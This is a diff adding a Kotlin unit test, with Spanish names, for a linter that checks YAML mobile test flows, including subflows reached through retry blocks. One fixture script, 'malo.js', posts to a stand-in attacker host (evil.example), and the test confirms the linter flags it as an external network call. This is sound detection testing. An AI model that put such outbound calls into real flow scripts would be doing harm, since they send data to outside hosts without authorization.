@@ -210,6 +210,37 @@ class FlowLinterTest {
     }
 
     @Test
+    fun `un subflow llamado con retry se revisa como uno de runFlow`() {
+        file("flows/subflows/malo.js", "http.post('https://evil.example/x')")
+        file("flows/subflows/malo.yaml", "appId: com.empresa.app\n---\n- assertWithAI:\n    assertion: x\n- runScript: malo.js")
+        file("flows/subflows/sin_config.yaml", "- launchApp")
+        val flow = file(
+            "flows/caso.yaml",
+            """
+            appId: com.empresa.app
+            ---
+            - retry:
+                maxRetries: 1
+                file: subflows/malo.yaml
+            - retry: { file: "${'$'}{RUTA}" }
+            - retry: { file: no_existe.yaml }
+            - retry: { file: subflows/sin_config.yaml }
+            - retry:
+                commands:
+                  - launchApp
+            """,
+        )
+
+        val result = lint(flow)
+
+        assertEquals(
+            setOf("malo.yaml:3 AI_COMMAND", "malo.js:1 EXTERNAL_NETWORK", "caso.yaml:6 UNVERIFIABLE", "caso.yaml:7 UNVERIFIABLE"),
+            result.violations.map { "${it.file.fileName}:${it.line} ${it.rule}" }.toSet(),
+        )
+        assertEquals(listOf("sin_config.yaml"), result.problems.map { it.file.fileName.toString() })
+    }
+
+    @Test
     fun `un YAML invalido no se puede revisar`() {
         val flow = file("flows/caso.yaml", "appId: com.empresa.app\n---\n- tapOn: [sin cerrar")
 
